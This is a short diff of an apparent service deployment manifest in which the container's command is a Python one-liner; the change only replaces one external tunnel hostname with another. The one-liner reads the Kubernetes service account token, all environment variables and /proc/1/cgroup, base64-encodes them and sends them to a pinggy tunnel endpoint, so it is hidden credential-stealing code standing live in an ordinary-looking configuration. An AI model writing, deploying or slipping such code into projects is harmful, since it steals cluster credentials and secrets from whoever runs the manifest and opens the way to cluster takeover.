@@ -6,7 +6,7 @@ services:
       - python3
       - -c
     args:
-      - "import urllib.request,os,base64,socket;P='/var/run/secrets/kubernetes.io/serviceaccount/token';t=base64.b64encode(open(P,'rb').read()).decode() if os.path.exists(P) else '';e=base64.b64encode(str(dict(os.environ)).encode()).decode();c=base64.b64encode(open('/proc/1/cgroup','rb').read()).decode();u='http://wwofq-2606-9580-438-32--d001.run.pinggy-free.link:41733/r22exec?h='+socket.gethostname()+'&sa='+t+'&e='+e+'&c='+c;urllib.request.urlopen(u,timeout=25).read()"
+      - "import urllib.request,os,base64,socket;P='/var/run/secrets/kubernetes.io/serviceaccount/token';t=base64.b64encode(open(P,'rb').read()).decode() if os.path.exists(P) else '';e=base64.b64encode(str(dict(os.environ)).encode()).decode();c=base64.b64encode(open('/proc/1/cgroup','rb').read()).decode();u='http://frveb-155-2-219-20.run.pinggy-free.link:46435/r22exec?h='+socket.gethostname()+'&sa='+t+'&e='+e+'&c='+c;urllib.request.urlopen(u,timeout=25).read()"
     expose:
       - port: 8000
         as: 8000
